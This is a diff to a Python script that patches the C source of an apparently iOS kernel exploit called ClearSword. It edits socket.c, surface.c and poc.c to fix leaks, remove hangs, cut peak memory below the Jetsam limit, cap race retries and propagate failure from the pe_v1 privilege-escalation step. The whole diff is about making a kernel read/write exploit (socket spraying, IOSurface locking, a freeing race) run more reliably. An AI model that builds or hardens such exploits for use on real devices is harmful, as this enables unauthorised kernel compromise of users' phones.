@@ -215,4 +215,82 @@ uint64_t pmap_from_task(uint64_t task) {
 
 (ROOT / "krw.c").write_text(KRW_C, encoding="utf-8")
 (ROOT / "kmem.c").write_text(KMEM_C, encoding="utf-8")
-print("[+] Patched ClearSword krw.c and kmem.c successfully.")
+
+# 3. Patch socket.c: free(socket_info) leak in spray_socket() and remove infinite hang in krw_sockets_leak_forever()
+sock_path = ROOT / "socket.c"
+sock_src = sock_path.read_text(encoding="utf-8")
+if "free(socket_info);" not in sock_src:
+    sock_src = sock_src.replace(
+        "    // save gencnt for this socket on this array\n    g_ctx.socket_pcb_ids[idx] = inp_gencnt;\n\n    return output_socket_port;",
+        "    // save gencnt for this socket on this array\n    g_ctx.socket_pcb_ids[idx] = inp_gencnt;\n    free(socket_info);\n\n    return output_socket_port;",
+    ).replace(
+        "    g_ctx.socket_pcb_ids[idx] = inp_gencnt;\r\n\r\n    return output_socket_port;",
+        "    g_ctx.socket_pcb_ids[idx] = inp_gencnt;\r\n    free(socket_info);\r\n\r\n    return output_socket_port;",
+    )
+sock_src = sock_src.replace(
+    "    if (control_socket_addr == 0 || rw_socket_addr == 0) {\n        LOG_ERR(\"couldn't find control_socket_addr || rw_socket_addr\");\n        while (1);\n    }",
+    "    if (control_socket_addr == 0 || rw_socket_addr == 0) {\n        LOG_ERR(\"couldn't find control_socket_addr || rw_socket_addr\");\n        return;\n    }",
+).replace(
+    "    if (control_socket_addr == 0 || rw_socket_addr == 0) {\r\n        LOG_ERR(\"couldn't find control_socket_addr || rw_socket_addr\");\r\n        while (1);\r\n    }",
+    "    if (control_socket_addr == 0 || rw_socket_addr == 0) {\r\n        LOG_ERR(\"couldn't find control_socket_addr || rw_socket_addr\");\r\n        return;\r\n    }",
+)
+sock_path.write_text(sock_src, encoding="utf-8")
+
+# 4. Patch surface.c: guard NULL surface and prevent assert(idx < MAX_LOCKED_SURFACES) crash
+surf_path = ROOT / "surface.c"
+surf_src = surf_path.read_text(encoding="utf-8")
+surf_src = surf_src.replace(
+    "    IOSurfaceRef surface = IOSurfaceCreate(properties);\n    IOSurfacePrefetchPages(surface);",
+    "    IOSurfaceRef surface = IOSurfaceCreate(properties);\n    if (surface) IOSurfacePrefetchPages(surface);",
+).replace(
+    "    IOSurfaceRef surface = IOSurfaceCreate(properties);\r\n    IOSurfacePrefetchPages(surface);",
+    "    IOSurfaceRef surface = IOSurfaceCreate(properties);\r\n    if (surface) IOSurfacePrefetchPages(surface);",
+).replace(
+    "    size_t idx = g_ctx.mlock_surfaces_count++;\n    assert(idx < MAX_LOCKED_SURFACES);",
+    "    if (g_ctx.mlock_surfaces_count >= MAX_LOCKED_SURFACES) return;\n    size_t idx = g_ctx.mlock_surfaces_count++;",
+).replace(
+    "    size_t idx = g_ctx.mlock_surfaces_count++;\r\n    assert(idx < MAX_LOCKED_SURFACES);",
+    "    if (g_ctx.mlock_surfaces_count >= MAX_LOCKED_SURFACES) return;\r\n    size_t idx = g_ctx.mlock_surfaces_count++;",
+)
+surf_path.write_text(surf_src, encoding="utf-8")
+
+# 5. Patch poc.c: reduce peak dirty RAM (6x64MB = 384MB vs 1GB Jetsam), munlock per mapping, cap retries & propagate failure
+poc_path = ROOT / "poc.c"
+poc_src = poc_path.read_text(encoding="utf-8")
+poc_src = poc_src.replace(
+    "    uint64_t n_of_total_search_mapping_pages = 0x1000 * 0x10;\n",
+    "    uint64_t n_of_total_search_mapping_pages = 0x1000 * 6;\n",
+).replace(
+    "    uint64_t n_of_total_search_mapping_pages = 0x1000 * 0x10;\r\n",
+    "    uint64_t n_of_total_search_mapping_pages = 0x1000 * 6;\r\n",
+).replace(
+    "    uint64_t search_mapping_size = 0x2000 * vm_page_size;\n",
+    "    uint64_t search_mapping_size = 0x1000 * vm_page_size;\n",
+).replace(
+    "    uint64_t search_mapping_size = 0x2000 * vm_page_size;\r\n",
+    "    uint64_t search_mapping_size = 0x1000 * vm_page_size;\r\n",
+).replace(
+    "    while (true) {",
+    "    bool overall_success = false;\n    for (int attempt = 0; attempt < 3; attempt++) {\n        g_ctx.mlock_surfaces_count = 0;",
+).replace(
+    "            // surface_munlock(search_mapping_address);\n",
+    "            surface_munlock(search_mapping_address);\n",
+).replace(
+    "            // surface_munlock(search_mapping_address);\r\n",
+    "            surface_munlock(search_mapping_address);\r\n",
+).replace(
+    "        if (success) {\n            break;\n        }\n    }\n\n    free(read_buffer);\n    free(write_buffer);\n    return KERN_SUCCESS;",
+    "        if (success) {\n            overall_success = true;\n            break;\n        }\n    }\n\n    free(read_buffer);\n    free(write_buffer);\n    return overall_success ? KERN_SUCCESS : KERN_FAILURE;",
+).replace(
+    "        if (success) {\r\n            break;\r\n        }\r\n    }\r\n\r\n    free(read_buffer);\r\n    free(write_buffer);\r\n    return KERN_SUCCESS;",
+    "        if (success) {\r\n            overall_success = true;\r\n            break;\r\n        }\r\n    }\r\n\r\n    free(read_buffer);\r\n    free(write_buffer);\r\n    return overall_success ? KERN_SUCCESS : KERN_FAILURE;",
+).replace(
+    "        pe_init();\n        pe_v1();",
+    "        pe_init();\n        kern_return_t kr_v1 = pe_v1();\n        if (kr_v1 != KERN_SUCCESS) {\n            atomic_store_explicit(&g_ctx.shared->go_sync, 0, memory_order_seq_cst);\n            atomic_store_explicit(&g_ctx.shared->race_sync, 1, memory_order_seq_cst);\n            pthread_join(g_ctx.free_thread, NULL);\n            close(g_ctx.write_fd);\n            close(g_ctx.read_fd);\n            return kr_v1;\n        }",
+).replace(
+    "        pe_init();\r\n        pe_v1();",
+    "        pe_init();\r\n        kern_return_t kr_v1 = pe_v1();\r\n        if (kr_v1 != KERN_SUCCESS) {\r\n            atomic_store_explicit(&g_ctx.shared->go_sync, 0, memory_order_seq_cst);\r\n            atomic_store_explicit(&g_ctx.shared->race_sync, 1, memory_order_seq_cst);\r\n            pthread_join(g_ctx.free_thread, NULL);\r\n            close(g_ctx.write_fd);\r\n            close(g_ctx.read_fd);\r\n            return kr_v1;\r\n        }",
+)
+poc_path.write_text(poc_src, encoding="utf-8")
+
+print("[+] Patched ClearSword krw.c, kmem.c, socket.c, surface.c, poc.c successfully.")
